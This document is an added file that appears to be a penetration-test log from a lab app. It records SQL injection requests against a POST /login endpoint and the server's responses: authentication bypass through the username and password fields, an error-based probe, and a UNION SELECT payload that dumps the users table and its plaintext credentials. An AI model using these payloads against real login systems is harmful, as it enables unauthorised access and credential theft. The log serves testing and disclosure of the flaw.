@@ -1,0 +1,107 @@
+=== 1) Baseline: wrong password for existing admin user ===
+REQUEST: POST /login username="admin" password="wrongpassword"
+STATUS: 200 OK
+CONTENT-TYPE: text/plain; charset=utf-8
+CONTENT-LENGTH: 395
+BODY (395 bytes):
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Login</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<p>Invalid credentials.</p>
+</body>
+</html>
+
+
+=== 2) Authentication bypass via username parameter ===
+REQUEST: POST /login username="' OR '1'='1' --" password="x"
+STATUS: 200 OK
+CONTENT-TYPE: text/plain; charset=utf-8
+CONTENT-LENGTH: 398
+BODY (398 bytes):
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Login</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<p>Welcome, admin (admin).</p>
+</body>
+</html>
+
+
+=== 3) Authentication bypass via password parameter (independent injection point) ===
+REQUEST: POST /login username="alice" password="' OR '1'='1"
+STATUS: 200 OK
+CONTENT-TYPE: text/plain; charset=utf-8
+CONTENT-LENGTH: 398
+BODY (398 bytes):
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Login</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<p>Welcome, admin (admin).</p>
+</body>
+</html>
+
+
+=== 4) Error-based confirmation via malformed username ===
+REQUEST: POST /login username="admin'" password="x"
+STATUS: 500 Internal Server Error
+CONTENT-TYPE: text/plain; charset=utf-8
+CONTENT-LENGTH: 36
+BODY (36 bytes):
+SQL error: unrecognized token: "x'"
+
+
+=== 5) UNION extraction of the users table (only) ===
+REQUEST: POST /login username="' OR 1=0 UNION SELECT 1,(SELECT group_concat(username||':'||password||':'||role) FROM users),'x' --" password="x"
+STATUS: 200 OK
+CONTENT-TYPE: text/plain; charset=utf-8
+CONTENT-LENGTH: 428
+BODY (428 bytes):
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Login</title>
+  <style>
+    body { font-family: sans-serif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }
+    input, textarea, button { display: block; margin: 0.35rem 0; }
+    textarea, input { width: 100%; }
+    li { margin: 0.35rem 0; }
+  </style>
+</head>
+<body>
+<p>Welcome, admin:admin:admin,alice:wonderland:user (x).</p>
+</body>
+</html>
+
+
+NOTE: Source basis: /app/server.py handle_login() builds the SQL with f-string interpolation of both username and password (raw, unescaped) and echoes the matched username/role. Scope: only POST /login was contacted; no other host/port.
+
